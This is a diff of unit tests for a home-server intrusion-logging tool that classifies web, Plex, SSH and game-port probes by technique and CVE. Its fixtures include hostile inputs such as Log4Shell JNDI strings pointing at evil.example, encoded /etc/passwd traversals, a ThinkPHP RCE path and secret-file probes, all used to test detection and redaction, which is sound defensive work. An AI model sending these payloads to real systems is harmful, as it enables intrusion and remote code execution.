@@ -13,19 +13,21 @@ import time
 import unittest
 from unittest.mock import Mock, patch
 from urllib.error import HTTPError, URLError
+from urllib.parse import parse_qsl
 
 import maxminddb
 
 import io
 from abuseipdb import REPORT_DELAY, AbuseIPDB
-from capture import interface_networks, packet
+from capture import Tracker, decode, identify, interface_networks
 from collector import Collector, Geo, Store, window
 from common import Client, UpstreamError
-from events import (KINDS, SEVERITIES, SEVERITY, home_networks, kinds_at_least, parse_authelia, parse_endlessh,
-                    parse_fail2ban, parse_flow, parse_forgejo_ssh, parse_hytale, parse_npm, parse_plex, parse_ssh,
-                    refine, traffic_origin)
+from events import (KINDS, PROTOCOLS, SEVERITIES, SEVERITY, TECHNIQUES, home_networks, kinds_at_least, parse_authelia,
+                    parse_endlessh, parse_fail2ban, parse_flow, parse_forgejo_ssh, parse_hytale, parse_npm, parse_plex,
+                    parse_plex_done, parse_ssh, refine, traffic_origin)
 from rdns import ReverseDNS, known, lookup
-from server import API, NANO, BadRequest, event_query, parameters, poll_windows, reputation_match
+from server import API, NANO, BadRequest, event_query, labelled, parameters, poll_windows, reputation_match
+from signatures import SIGNATURES, TEMPLATES, classify
 from ssh_keys import SSHKeys
 from networks import FEEDS, Networks
 from update_intelligence import ranges, refresh_prefixes
@@ -34,9 +36,10 @@ from update_intelligence import ranges, refresh_prefixes
 IP = "8.8.8.8"
 
 
-def npm_line(path="/.env", status=404, stamp=None):
+def npm_line(path="/.env", status=404, stamp=None, method="GET", agent="UA", host="example.test"):
     stamp = stamp or datetime.now(timezone.utc).strftime("%d/%b/%Y:%H:%M:%S %z")
-    return f'[{stamp}] - {status} {status} - GET https example.test "{path}" [Client {IP}] [Length 0] [Gzip -] [Sent-to app] "UA" "-"'
+    return (f'[{stamp}] - {status} {status} - {method} https {host} "{path}" [Client {IP}] [Length 0] [Gzip -] '
+            f'[Sent-to app] "{agent}" "-"')
 
 
 class ParserTests(unittest.TestCase):
@@ -80,9 +83,9 @@ class ParserTests(unittest.TestCase):
         self.assertIsNone(parse_ssh(f"Accepted key ED25519 SHA256:abc123 found at /etc/ssh/authorized_keys.d/admin:3", 100))
 
     def test_npm_classifies_evidence_without_leaking_queries(self):
-        item = parse_npm(npm_line("/.env?password=secret"))
+        item = parse_npm(npm_line("/.env?password=hunter2"))
         self.assertEqual(item["path"], "/.env")
-        self.assertNotIn("secret", json.dumps(item))
+        self.assertNotIn("hunter2", json.dumps(item))
         self.assertEqual(item["verdict"], "suspected")
         self.assertEqual(parse_npm(npm_line().replace("GET https", "GET http"))["port"], 80)
         self.assertEqual(parse_npm(npm_line("/ordinary-page", 401))["kind"], "http_denied")
@@ -102,7 +105,82 @@ class ParserTests(unittest.TestCase):
         item = parse_flow(json.dumps({"schema": "attacks-flow-v1", "ip": IP, "port": 36676,
                                      "sourcePort": 1234, "protocol": "tcp"}), 100)
         self.assertEqual((item["type"], item["verdict"]), ("minecraft", "unclassified"))
+        self.assertNotIn("technique", item, "a flow from before protocol labels stays unclassified")
         self.assertIsNone(parse_flow('{"schema":"attacks-flow-v1","ip":"127.0.0.1","port":36676}', 100))
+
+    def test_flow_labels_say_what_a_connection_was(self):
+        def flow(port=36676, protocol="tcp", **labels):
+            return parse_flow(json.dumps({"schema": "attacks-flow-v1", "ip": IP, "port": port, "sourcePort": 1234,
+                                          "protocol": protocol, "at": 95.5, **labels}), 100)
+        cases = [
+            ({"handshake": "data", "payload": "minecraft-status", "gameVersion": 767}, ("game_ping", "server-ping", "minecraft")),
+            ({"handshake": "data", "payload": "minecraft-login"}, ("game_join", "join", "minecraft")),
+            ({"handshake": "data", "payload": "minecraft-login", "exploit": "log4shell"}, ("game_exploit", "exploit", "minecraft")),
+            ({"handshake": "data", "payload": "http"}, ("port_scan", "wrong-protocol", "minecraft")),
+            ({"handshake": "reset", "syn": "raw"}, ("port_scan", "syn-scan", "minecraft")),
+            ({"handshake": "silent", "syn": "os"}, ("service_connection", "connect", "minecraft")),
+            ({"port": 32400, "handshake": "data", "payload": "tls"}, ("service_connection", None, "plex")),
+            ({"port": 32400, "handshake": "data", "payload": "minecraft-status"}, ("port_scan", "wrong-protocol", "plex")),
+            ({"port": 28, "handshake": "unanswered", "syn": "os"}, ("ssh_probe", "syn-scan", "ssh")),
+            ({"port": 36681, "handshake": "data", "payload": "minecraft-status"}, ("port_scan", "port-scan", "minecraft")),
+            ({"port": 36676, "protocol": "udp", "payload": "minecraft-query"}, ("game_ping", "server-ping", "minecraft")),
+            ({"port": 5205, "protocol": "udp", "payload": "quic"}, ("service_connection", None, "game")),
+            ({"port": 5205, "protocol": "udp", "payload": "dns"}, ("port_scan", "wrong-protocol", "game")),
+        ]
+        for labels, expected in cases:
+            item = flow(**labels)
+            self.assertEqual((item["kind"], item.get("technique"), item["type"]), expected, labels)
+            self.assertEqual(item["timestamp"], 95.5, "the SYN's time, not when the connection settled")
+        self.assertIn("HTTP", flow(handshake="data", payload="http")["reason"])
+        self.assertEqual(flow(handshake="data", payload="minecraft-login", exploit="log4shell")["cves"], "CVE-2021-44228,CVE-2021-45046")
+        forged = flow(handshake="nope", payload="<script>", gameVersion="1", gameAddress="x", scanner="evil")
+        self.assertEqual({key for key in forged if key in ("handshake", "payload", "gameVersion", "gameAddress", "scanner")}, set())
+        self.assertEqual(flow(at=500)["timestamp"], 100, "an implausible SYN time is ignored")
+
+    def test_web_requests_are_classified_with_query_and_agent_but_keep_neither_query(self):
+        item = parse_npm(npm_line("/index.php?s=/index/\\think\\app/invokefunction&function=call_user_func_array",
+                                  agent="Mozilla/5.0 zgrab/0.x"))
+        self.assertEqual((item["kind"], item["technique"], item["cves"], item["path"]),
+                         ("http_probe", "exploit", "CVE-2018-25270,CVE-2019-9082", "/index.php"))
+        self.assertEqual((item["userAgent"], item["tool"]), ("Mozilla/5.0 zgrab/0.x", "ZGrab"))
+        self.assertNotIn("call_user_func_array", json.dumps(item))
+        self.assertEqual(parse_npm(npm_line("/?x=${jndi:ldap://a/b}"))["signature"], "log4shell")
+        self.assertEqual(parse_npm(npm_line("/", 404, agent="${jndi:ldap://a/b}"))["cves"], "CVE-2021-44228,CVE-2021-45046")
+        self.assertEqual(parse_npm(npm_line("/.env"))["technique"], "secrets")
+        self.assertEqual(parse_npm(npm_line("/wp-content/plugins/hippoo/readme.txt"))["technique"], "exploit")
+        self.assertEqual(parse_npm(npm_line("/solr/admin/info/system", 200))["kind"], "http_recon")
+        self.assertEqual(parse_npm(npm_line("/robots.txt", 403))["technique"], "crawler")
+        self.assertIsNone(parse_npm(npm_line("/robots.txt", 404)), "crawler files alone are not events")
+        # The CVE path table only applies when nothing here served the request.
+        self.assertEqual(parse_npm(npm_line("/login/hostinfo.cgi", 404))["cves"], "CVE-2024-54763")
+        self.assertIsNone(parse_npm(npm_line("/api/v1/repos/search?limit=1", 200, host="git.example.test")))
+        self.assertIsNone(parse_npm(npm_line("/login/hostinfo.cgi", 200)))
+        self.assertEqual(parse_npm(npm_line("/mcp", 401, host="mcp-tcad.example.test"))["kind"], "http_denied")
+
+    def test_default_site_lines_are_summarised_signature_matches(self):
+        stamp = datetime.now(timezone.utc).strftime("%d/%b/%Y:%H:%M:%S %z")
+        line = f'{IP} - - [{stamp}] "GET /.git/config HTTP/1.1" 404 153 "-" "Mozilla/5.0"'
+        item = parse_npm(line)
+        self.assertEqual((item["kind"], item["service"], item["technique"], item["status"]),
+                         ("http_probe", "NPM default site", "secrets", 404))
+        self.assertNotIn("host", item)
+        self.assertTrue(item["throttle"].startswith(f"default:{IP}:secrets-vcs:"))
+        self.assertIsNone(parse_npm(line.replace("/.git/config", "/")), "an unclassified request by IP is not an event")
+        self.assertIsNone(parse_npm(line.replace(IP, "192.168.1.5")))
+
+    def test_signatures_prefer_specific_families_to_the_cve_table(self):
+        for path, technique in (("/info.php", "exposure"), ("/../../etc/passwd", "traversal"), ("//.env", "secrets"),
+                                ("/wp-json/wp/v2/posts", "fingerprint"), ("/jmx-console/", "exploit"),
+                                ("/cgi-bin/cgi-bin/cgi-bin/cache.php", "webshell"), ("/wp-includes/x/wp-login.php", "webshell"),
+                                ("/wp-login.php", "login"), ("/blog/wp-login.php", "login"), ("/@fs/etc/passwd?raw??", "exploit")):
+            self.assertEqual(classify("GET", path, served=False).technique, technique, path)
+        self.assertEqual(classify("GET", "/@fs/etc/passwd?raw??").cves, ("CVE-2025-30208",))
+        self.assertEqual(classify("GET", "/device.rsp?opt=user&cmd=list").cves, ("CVE-2018-9995",))
+        self.assertEqual(classify("GET", "/cgi-bin/.%2e/.%2e/etc/passwd").cves, ("CVE-2021-41773",))
+        self.assertEqual(classify("GET", "/icons/.%%32%65/.%%32%65/etc/passwd").cves, ("CVE-2021-42013",))
+        self.assertIsNone(classify("GET", "/mcp", host="mcp-tcad.example.test"))
+        self.assertEqual(len({item.id for item in SIGNATURES}), len(SIGNATURES))
+        self.assertTrue(TEMPLATES.load() and TEMPLATES.commit)
 
     def test_forgejo_ssh_reuses_ssh_kinds_but_only_for_bare_sshd_lines(self):
         denied = parse_forgejo_ssh(f"User root from {IP} not allowed because not listed in AllowUsers", 100)
@@ -143,8 +221,24 @@ class ParserTests(unittest.TestCase):
         stream = plex("GET /video/:/transcode/universal/session/0a1b2c3d-1111-2222-3333-444455556666/base/12.ts")
         self.assertEqual((stream["kind"], stream["path"]), ("plex_public", "/video/:/transcode/universal/session/[session]"))
         for request in ("GET /", "HEAD /", "GET /mcp", "GET /robots.txt", "PRI *"):
-            self.assertEqual(plex(request)["kind"], "plex_probe", request)
+            self.assertIn(plex(request)["kind"], ("plex_probe", "http_recon"), request)
+        self.assertEqual(plex("GET /")["kind"], "plex_probe")
+        self.assertEqual((plex("PRI *")["kind"], plex("PRI *")["technique"]), ("http_recon", "scanner"))
         self.assertEqual(plex("GET /.env?x=secret")["path"], "/.env")
+        traversal = plex("GET /..%2F..%2F..%2Fetc%2Fpasswd")
+        self.assertEqual((traversal["kind"], traversal["type"], traversal["technique"]), ("http_probe", "plex", "traversal"))
+        timeline = plex("GET /player/timeline/subscribe?protocol=http%3A%2F%2Fevil.example&port=80")
+        self.assertEqual((timeline["kind"], timeline["cves"]), ("http_probe", "CVE-2026-96652"))
+        self.assertNotIn("evil", json.dumps(timeline))
+        # A token doesn't excuse Plex2Shell's later, authenticated steps.
+        stolen = plex("PUT /:/prefs?TranscoderH264Options=dump-yuv", " Signed-in Token (owner)")
+        self.assertEqual((stolen["kind"], stolen["cves"]), ("http_probe", "CVE-2026-96656"))
+        self.assertNotIn("owner", json.dumps(stolen))
+        self.assertEqual(plex("OPTIONS /:/timeline")["kind"], "plex_public", "a browser's CORS preflight")
+        self.assertEqual(plex("GET /login/hostinfo.cgi")["cves"], "CVE-2024-54763")
+        self.assertEqual(plex("GET /")["requestId"], "74fa2")
+        self.assertEqual(parse_plex_done("Dec 11, 2026 13:39:58.294 [1] DEBUG - Completed: [8.8.8.8:49658] 400 GET "
+                                         "/..%2F..%2Fetc%2Fpasswd (5 live) #6ed54 0ms 265 bytes"), ("6ed54", 400))
         for source in ("LAN", "Loopback"):
             self.assertIsNone(parse_plex(f"Nov 24, 2026 09:56:57.701 [1] DEBUG - Request: [{IP}:1 ({source})] GET / (6 live) #a"))
         self.assertIsNone(parse_plex("Nov 24, 2026 09:56:57.701 [1] DEBUG - Request: [192.168.1.5:1 (WAN)] GET / (6 live) #a"))
@@ -168,19 +262,46 @@ class ParserTests(unittest.TestCase):
         self.assertIn("plex_probe", kinds_at_least("suspicious"))
 
 
-def ethernet(ipv6=False, udp=False, port=36676, flags=2, fragment=False, extension=False):
+def ethernet(ipv6=False, udp=False, port=36676, flags=2, fragment=False, extension=False, payload=b"", options=b"",
+             ip_id=0, pad=0, source_port=2345):
     source = ipaddress.ip_address("2001:4860:4860::8888" if ipv6 else IP).packed
-    transport = struct.pack("!HH", 2345, port) + bytes(4 if udp else 16)
-    if not udp:
-        transport = transport[:13] + bytes([flags]) + transport[14:]
+    if udp:
+        transport = struct.pack("!HHHH", source_port, port, 8 + len(payload), 0) + payload
+    else:
+        length = 20 + len(options)
+        transport = struct.pack("!HHIIBBHHH", source_port, port, 1000, 0, (length // 4) << 4, flags, 64240, 0, 0) + options + payload
     protocol = 17 if udp else 6
     if ipv6:
-        header = bytes([0x60, 0, 0, 0, 0, len(transport), 0 if extension else protocol, 64]) + source + bytes(16)
-        if extension:
-            header += bytes([protocol, 0]) + bytes(6)
+        extra = bytes([protocol, 0]) + bytes(6) if extension else b""
+        header = (bytes([0x60, 0, 0, 0]) + struct.pack("!H", len(extra) + len(transport))
+                  + bytes([0 if extension else protocol, 64]) + source + bytes(16) + extra)
     else:
-        header = bytes([0x45, 0, 0, 40, 0, 0, 0, 1 if fragment else 0, 64, protocol, 0, 0]) + source + bytes(4)
-    return bytes(12) + (b"\x86\xdd" if ipv6 else b"\x08\x00") + header + transport + b"NOT-RETAINED-PAYLOAD"
+        header = (bytes([0x45, 0]) + struct.pack("!HH", 20 + len(transport), ip_id)
+                  + bytes([0, 1 if fragment else 0, 64, protocol, 0, 0]) + source + bytes(4))
+    # Ethernet pads short frames; the padding must never read as payload.
+    return bytes(12) + (b"\x86\xdd" if ipv6 else b"\x08\x00") + header + transport + bytes(pad)
+
+
+# A Linux SYN's options: MSS, SACK permitted, timestamps, NOP, window scale.
+OS_OPTIONS = bytes.fromhex("020405b4" "0402" "080a0000000000000000" "01" "030307")
+
+
+def varint(value):
+    out = b""
+    while True:
+        byte, value = value & 0x7F, value >> 7
+        out += bytes([byte | (0x80 if value else 0)])
+        if not value:
+            return out
+
+
+def minecraft(state, host="cities.danteb.com", version=767, name=None):
+    body = varint(0) + varint(version) + varint(len(host)) + host.encode() + struct.pack("!H", 36676) + varint(state)
+    data = varint(len(body)) + body
+    if name is not None:
+        login = varint(0) + varint(len(name)) + name.encode() + bytes(16)
+        data += varint(len(login)) + login
+    return data
 
 
 class CaptureTests(unittest.TestCase):
@@ -205,16 +326,62 @@ class CaptureTests(unittest.TestCase):
             with self.assertRaises(ValueError):
                 home_networks(invalid)
 
-    def test_ipv4_syn_and_ipv6_udp_headers_only(self):
-        item = packet(bytearray(ethernet()))
-        self.assertEqual(item["ip"], IP)
-        self.assertNotIn("PAYLOAD", json.dumps(item))
-        self.assertIsNone(packet(ethernet(flags=18)))
-        self.assertIsNone(packet(ethernet(fragment=True)))
-        self.assertIsNone(packet(ethernet(port=443)))
-        self.assertEqual(packet(ethernet(ipv6=True, udp=True, port=5205, extension=True))["protocol"], "udp")
-        self.assertIsNone(packet(b"\x00" * 10))
-        self.assertIsNone(packet(ethernet(), linktype=113))
+    def test_decode_reads_headers_and_bounds_payload_by_ip_length(self):
+        item = decode(bytearray(ethernet(pad=6)))
+        self.assertEqual((item["ip"], item["protocol"], item["flags"], item["payload"]), (IP, "tcp", 2, b""))
+        self.assertEqual(decode(ethernet(options=OS_OPTIONS))["options"], (2, 4, 8, 1, 3))
+        self.assertIsNone(decode(ethernet(fragment=True)))
+        self.assertIsNone(decode(ethernet(port=443)))
+        udp = decode(ethernet(ipv6=True, udp=True, port=5205, extension=True, payload=b"\xc0abc"))
+        self.assertEqual((udp["protocol"], udp["payload"], udp["size"]), ("udp", b"\xc0abc", 4))
+        self.assertIsNone(decode(b"\x00" * 10))
+        self.assertIsNone(decode(ethernet(), linktype=113))
+
+    def test_connections_settle_into_one_record_without_payload(self):
+        tracker = Tracker()
+        segment = lambda now, **values: tracker.segment(decode(ethernet(**values)), now)
+        # A raw-packet scanner: no SACK or window-scale options, ZMap's IP ID, then a reset.
+        self.assertIsNone(segment(100, ip_id=54321))
+        reset = segment(100.1, flags=0x04)
+        self.assertEqual({key: reset[key] for key in ("handshake", "syn", "scanner", "at")},
+                         {"handshake": "reset", "syn": "raw", "scanner": "ZMap", "at": 100})
+        self.assertNotIn("payload", reset)
+        # A real client: handshake, then a Minecraft status ping.
+        self.assertIsNone(segment(200, options=OS_OPTIONS, source_port=3000))
+        self.assertIsNone(segment(200.1, flags=0x10, source_port=3000))
+        ping = segment(200.2, flags=0x18, source_port=3000, payload=minecraft(1))
+        self.assertEqual({key: ping[key] for key in ("handshake", "syn", "payload", "gameVersion", "gameAddress")},
+                         {"handshake": "data", "syn": "os", "payload": "minecraft-status", "gameVersion": 767, "gameAddress": "name"})
+        self.assertNotIn("danteb", json.dumps(ping))
+        # Silent, closed and unanswered connections settle too.
+        segment(300, options=OS_OPTIONS, source_port=4000)
+        segment(300.1, flags=0x10, source_port=4000)
+        segment(301, options=OS_OPTIONS, source_port=4001)
+        segment(302, options=OS_OPTIONS, source_port=4002)
+        segment(302.1, flags=0x10, source_port=4002)
+        self.assertEqual(segment(302.2, flags=0x11, source_port=4002)["handshake"], "closed")
+        self.assertEqual([(record["sourcePort"], record["handshake"]) for record in tracker.expire(309.5)],
+                         [(4000, "silent"), (4001, "unanswered")])
+        self.assertEqual(tracker.pending, {})
+        self.assertIsNone(segment(400, flags=0x10, source_port=5000), "an established flow is not a new connection")
+
+    def test_first_bytes_become_a_label_and_names_are_never_kept(self):
+        login = identify(minecraft(2, host="203.0.113.9", name="${jndi:ldap://evil.example/a}"))
+        self.assertEqual(login, {"payload": "minecraft-login", "gameVersion": 767, "gameAddress": "ip", "exploit": "log4shell"})
+        self.assertEqual(identify(minecraft(2, name="Steve")), {"payload": "minecraft-login", "gameVersion": 767, "gameAddress": "name"})
+        self.assertEqual(identify(b"\xfe\x01\xfa\x00\x0b")["payload"], "minecraft-legacy-ping")
+        cases = {b"GET / HTTP/1.1\r\n": "http", b"\x16\x03\x01\x02\x00\x01": "tls", b"SSH-2.0-Go\r\n": "ssh",
+                 b"OPTIONS sip:nm SIP/2.0\r\n": "sip", b"\r\n\r\n": "blank-lines", b"\x00\x00\x00\x2f\xffSMBr": "smb",
+                 b"*1\r\n$4\r\nPING\r\n": "redis", b"JDWP-Handshake": "jdwp", b"hello there": "text", b"\x01\x02\x03": "binary"}
+        for data, label in cases.items():
+            self.assertEqual(identify(data), {"payload": label}, data)
+        raknet = bytes.fromhex("00ffff00fefefefefdfdfdfd12345678")
+        udp = {b"\xfe\xfd\x09\x00\x00\x00\x01": "minecraft-query", b"\x01" + bytes(8) + raknet + bytes(8): "bedrock-ping",
+               bytes.fromhex("1234010000010000000000000776657273696f6e0462696e640000100003"): "dns"}
+        for data, label in udp.items():
+            self.assertEqual(identify(data, "udp"), {"payload": label}, data)
+        self.assertEqual(identify(b"\xc3" + bytes(40), "udp", 1250), {"payload": "quic"})
+        self.assertEqual(set(identify(b"GET /").values()) <= set(PROTOCOLS), True)
 
 
 class StateTests(unittest.TestCase):
@@ -371,6 +538,7 @@ class StateTests(unittest.TestCase):
         flow = lambda ip, port, at: parse_flow(json.dumps({"schema": "attacks-flow-v1", "ip": ip, "port": port,
                                                            "sourcePort": 1234, "protocol": "tcp"}), at)
         self.assertEqual(collector.companion(flow("8.8.4.4", 29778, 100))["kind"], "port_scan")
+        self.assertEqual(collector.companion(flow("8.8.4.4", 29778, 100))["technique"], "port-scan")
         collector.companion(flow("9.9.9.9", 7778, 100))
         self.assertEqual(collector.companion(flow("9.9.9.9", 29778, 102))["kind"], "service_connection")
         self.assertEqual(collector.companion(flow("9.9.9.9", 29778, 800))["kind"], "port_scan")
@@ -464,6 +632,32 @@ class StateTests(unittest.TestCase):
         for value, expected in cases:
             geo.reader.get.return_value = value
             self.assertEqual(geo.enrich(self.item)["location"], expected)
+        regions = {("US", "Texas"): "US-TX", ("US", "District of Columbia"): "US-DC", ("GB", "Wales"): "GB-WLS",
+                   ("GB", "Scotland"): "GB-SCT", ("US", "Unlisted"): None, ("NL", "Wales"): None}
+        for (country, state), expected in regions.items():
+            geo.reader.get.return_value = record(country, "Somewhere", "Town", state)
+            self.assertEqual(geo.enrich(self.item).get("region"), expected, (country, state))
+
+    def test_plex_requests_wait_for_their_response_status(self):
+        logdir = self.root / "plex-status"
+        logdir.mkdir()
+        stamp = datetime.now(timezone.utc).strftime("%b %d, %Y %H:%M:%S.%f")[:-3]
+        (logdir / "Plex Media Server.log").write_text(
+            f"{stamp} [1] DEBUG - Request: [{IP}:5000 (WAN)] GET /..%2F..%2Fetc%2Fpasswd (5 live) #6ed54 Signed-in\n"
+            f"{stamp} [1] ERROR - Error parsing HTTP request: ET /..%2F..%2Fetc%2Fpasswd HTTP/1.1\n"
+            f"{stamp} [1] DEBUG - Request: [8.8.4.4:5000 (WAN)] GET /nope (5 live) #aaaa1 Signed-in\n"
+            f"{stamp} [1] DEBUG - Completed: [{IP}:5000] 400 GET /..%2F..%2Fetc%2Fpasswd (5 live) #6ed54 0ms 265 bytes\n",
+            encoding="utf-8")
+        geo = Mock()
+        geo.enrich.side_effect = lambda value: value
+        collector = Collector(self.store, Mock(), geo, self.root, plex=logdir)
+        collector.keys, collector.networks = Mock(), Mock()
+        collector.keys.annotate.side_effect = collector.networks.enrich.side_effect = lambda value: value
+        collector.plex_logs(time.time())
+        rows = {item["ip"]: item for item in (json.loads(body) for (body,) in self.store.db.execute("SELECT body FROM outbox"))}
+        self.assertEqual((rows[IP]["kind"], rows[IP]["status"], rows[IP]["technique"]), ("http_probe", 400, "traversal"))
+        self.assertNotIn("status", rows["8.8.4.4"], "a response logged after this read is not waited for")
+        self.assertNotIn("requestId", rows[IP])
 
     def test_public_key_recognition_is_user_scoped_and_fails_visibly(self):
         raw = b"\x00\x00\x00\x0bssh-ed25519" + b"\x00\x00\x00\x20" + bytes(range(32))
@@ -621,7 +815,7 @@ class QueryTests(unittest.TestCase):
                                    "country": "NL", "asn": "14061", "ip": IP}, time.time())
         self.assertIn('type=~"ssh|plex"', query)
         self.assertIn('| verdict=~"failure|suspected"', query)
-        self.assertIn('| kind=~"auth_failure|http_probe|ssh_accepted_unknown|ssh_ban|ssh_failure"', query)
+        self.assertIn('| kind=~"auth_failure|game_exploit|http_probe|ssh_accepted_unknown|ssh_ban|ssh_failure"', query)
         self.assertIn('| countryCode="NL" | asn="14061"', query)
         self.assertNotIn("kind=~", event_query({"severity": "info"}, time.time())[0])
         for params in ({"type": "ssh,ssh"}, {"type": "ssh,nope"}, {"outcome": "failure,"}, {"severity": "severe"},
@@ -683,24 +877,51 @@ class QueryTests(unittest.TestCase):
 
     def test_facets_merge_kinds_into_severity_and_reject_picker_filters(self):
         loki = Mock()
-        loki.request.return_value = {"status": "success", "data": {"resultType": "vector", "result": [
+        rows = {"status": "success", "data": {"resultType": "vector", "result": [
             {"metric": {"type": "plex", "verdict": "observed", "kind": "plex_client"}, "value": [1, "4"]},
             {"metric": {"type": "plex", "verdict": "observed", "kind": "plex_reachability"}, "value": [1, "2"]},
             {"metric": {"type": "plex", "verdict": "observed", "kind": "plex_public"}, "value": [1, "3"]},
+            {"metric": {"type": "web", "verdict": "suspected", "kind": "http_probe", "technique": "exploit"}, "value": [1, "5"]},
             {"metric": {"type": "nope", "verdict": "observed", "kind": "x"}, "value": [1, "9"]}]}}
+        cves = {"status": "success", "data": {"resultType": "vector", "result": [
+            {"metric": {"cves": "CVE-2021-44228,CVE-2021-45046"}, "value": [1, "3"]},
+            {"metric": {"cves": "CVE-2021-44228"}, "value": [1, "2"]}]}}
+        loki.request.side_effect = lambda path, params: cves if "sum by (cves)" in params["query"] else rows
         collector = Mock()
         collector.request.return_value = {"ownTraffic": {"state": "ready", "networks": []}}
-        result = API(loki, Mock(), collector).facets({"range": "7d", "country": "NL"})
+        result = API(loki, Mock(), collector).facets({"range": "7d", "country": "NL", "cve": "CVE-2021-44228"})
         self.assertCountEqual(result["counts"], [
-            {"type": "plex", "outcome": "observed", "severity": "info", "count": 6.0},
-            {"type": "plex", "outcome": "observed", "severity": "low", "count": 3.0}])
-        query = loki.request.call_args[0][1]["query"]
-        self.assertIn('| countryCode="NL"', query)
-        self.assertIn("keep type,verdict,kind [7d]", query)
-        self.assertIn('origin!~"own|poller"', query)
-        for params in ({"type": "ssh"}, {"severity": "high"}, {"outcome": "failure"}, {"after": "1"}):
+            {"type": "plex", "outcome": "observed", "severity": "info", "technique": "", "count": 6.0},
+            {"type": "plex", "outcome": "observed", "severity": "low", "technique": "", "count": 3.0},
+            {"type": "web", "outcome": "suspected", "severity": "high", "technique": "exploit", "count": 5.0}])
+        self.assertEqual(result["cves"], [{"cve": "CVE-2021-44228", "count": 5.0}, {"cve": "CVE-2021-45046", "count": 3.0}])
+        queries = [call.args[1]["query"] for call in loki.request.call_args_list]
+        counted = next(query for query in queries if "keep type" in query)
+        listed = next(query for query in queries if "sum by (cves)" in query)
+        self.assertIn('| countryCode="NL"', counted)
+        self.assertIn("keep type,verdict,kind,technique [7d]", counted)
+        self.assertIn('origin!~"own|poller"', counted)
+        self.assertIn('cves=~"(.*,)?(CVE-2021-44228)(,.*)?"', counted)
+        self.assertNotIn("CVE-2021-44228", listed, "the CVE list itself ignores the chosen CVE")
+        for params in ({"type": "ssh"}, {"severity": "high"}, {"outcome": "failure"}, {"after": "1"}, {"technique": "exploit"}):
             with self.assertRaises(BadRequest, msg=params):
                 API(loki, Mock(), collector).facets(params)
+
+    def test_technique_and_cve_filters_and_read_time_labels(self):
+        query, _, _ = event_query({"technique": "exploit,syn-scan", "cve": "CVE-2017-9841,CVE-2021-44228"}, time.time())
+        self.assertIn('| technique=~"exploit|syn\\\\-scan"', query)
+        self.assertIn('| cves=~"(.*,)?(CVE-2017-9841|CVE-2021-44228)(,.*)?"', query)
+        for params in ({"technique": "nope"}, {"cve": "CVE-17-1"}, {"cve": 'CVE-2017-9841" or "'},
+                       {"cve": "CVE-2017-9841,CVE-2017-9841"}, {"cve": "CVE-2017-9841,"}):
+            with self.assertRaises(BadRequest, msg=params):
+                event_query(params, time.time())
+        old = {"id": "a", "type": "web", "kind": "http_probe", "ip": IP, "path": "/.git/config", "method": "GET", "status": 404}
+        self.assertEqual({key: labelled(old)[key] for key in ("technique", "signature", "techniqueInferred")},
+                         {"technique": "secrets", "signature": "secrets-vcs", "techniqueInferred": True})
+        plex = {"id": "b", "type": "plex", "kind": "plex_probe", "ip": IP, "path": "/login/hostinfo.cgi", "method": "GET"}
+        self.assertEqual(labelled(plex)["cves"], "CVE-2024-54763")
+        self.assertEqual(labelled({**old, "technique": "exposure"})["technique"], "exposure", "stored labels win")
+        self.assertNotIn("technique", labelled({**old, "path": "/ordinary"}))
 
     def test_reputation_match_mirrors_the_pickers_and_needs_a_key(self):
         grades = {"high": ["1.2.3.4"], "medium": ["5.6.7.8"], "clean": ["2001:db8::1"], "reported": ["9.9.9.9", "1.2.3.4"]}
@@ -765,9 +986,11 @@ class QueryTests(unittest.TestCase):
 
     def test_facets_split_counts_by_reputation_only_with_a_key(self):
         loki = Mock()
-        loki.request.return_value = {"status": "success", "data": {"resultType": "vector", "result": [
+        empty = {"status": "success", "data": {"resultType": "vector", "result": []}}
+        counted = {"status": "success", "data": {"resultType": "vector", "result": [
             {"metric": {"type": "ssh", "verdict": "failure", "kind": "ssh_failure", "ip": ip}, "value": [1, "2"]}
             for ip in ("1.2.3.4", "5.6.7.8", "9.9.9.9", "7.7.7.7")]}}
+        loki.request.side_effect = lambda path, params: empty if "sum by (cves)" in params["query"] else counted
         collector = Mock()
         grades = {"enabled": True, "grades": {"high": ["1.2.3.4"], "medium": [], "clean": ["5.6.7.8"], "reported": ["1.2.3.4", "9.9.9.9"]}}
         collector.request.side_effect = lambda path, params=None: grades if path == "/reputation/grades" else {
@@ -776,19 +999,20 @@ class QueryTests(unittest.TestCase):
         self.assertTrue(result["reputation"])
         self.assertCountEqual([(row["reputation"], row["reported"], row["count"]) for row in result["counts"]],
                               [("high", True, 2), ("clean", False, 2), ("unchecked", True, 2), ("unchecked", False, 2)])
-        self.assertEqual(loki.request.call_count, 1)
-        query = loki.request.call_args[0][1]["query"]
-        self.assertIn("sum by (type,verdict,kind,ip)", query)
-        self.assertNotIn("ip=~", query)
+        self.assertEqual(loki.request.call_count, 2)
+        queries = [call.args[1]["query"] for call in loki.request.call_args_list]
+        self.assertTrue(any("sum by (type,verdict,kind,technique,ip)" in query for query in queries))
+        self.assertFalse(any("ip=~" in query for query in queries))
         grades = {"enabled": False}
         loki.request.reset_mock()
-        loki.request.return_value = {"status": "success", "data": {"resultType": "vector", "result": [
+        counted = {"status": "success", "data": {"resultType": "vector", "result": [
             {"metric": {"type": "ssh", "verdict": "failure", "kind": "ssh_failure"}, "value": [1, "2"]}]}}
         result = API(loki, Mock(), collector).facets({"range": "24h"})
         self.assertFalse(result["reputation"])
-        self.assertEqual(loki.request.call_count, 1)
+        self.assertEqual(loki.request.call_count, 2)
         self.assertNotIn("reputation", result["counts"][0])
-        self.assertIn("sum by (type,verdict,kind) ", loki.request.call_args[0][1]["query"])
+        self.assertTrue(any("sum by (type,verdict,kind,technique) " in call.args[1]["query"]
+                            for call in loki.request.call_args_list))
 
     def test_saturated_timestamp_fails_instead_of_skipping(self):
         client = Mock()
@@ -848,7 +1072,7 @@ class QueryTests(unittest.TestCase):
         api.events({})
         query = loki.request.call_args.args[1]["query"]
         self.assertIn('origin!~"own|poller"', query)
-        self.assertIn('| (ip != "208.69.78.130" or port != "5205" or kind !~ "service_connection|hytale_rejected"'
+        self.assertIn('| (ip != "208.69.78.130" or port != "5205" or kind !~ "service_connection|game_ping|hytale_rejected"'
                       ' or (timestamp >= 20.000000 and (timestamp < 55.000000 or timestamp >= 80.000000)))', query)
         events = {item["id"]: item for item in api.events({"pollers": "1"})["events"]}
         # Only unjudged polls are the poller's: from before classification, and its confirming
@@ -1058,6 +1282,63 @@ class AbuseIPDBTests(unittest.TestCase):
         abuse.observe({"ip": self.IP, "kind": "ssh_failure", "origin": "external", "timestamp": time.time()})
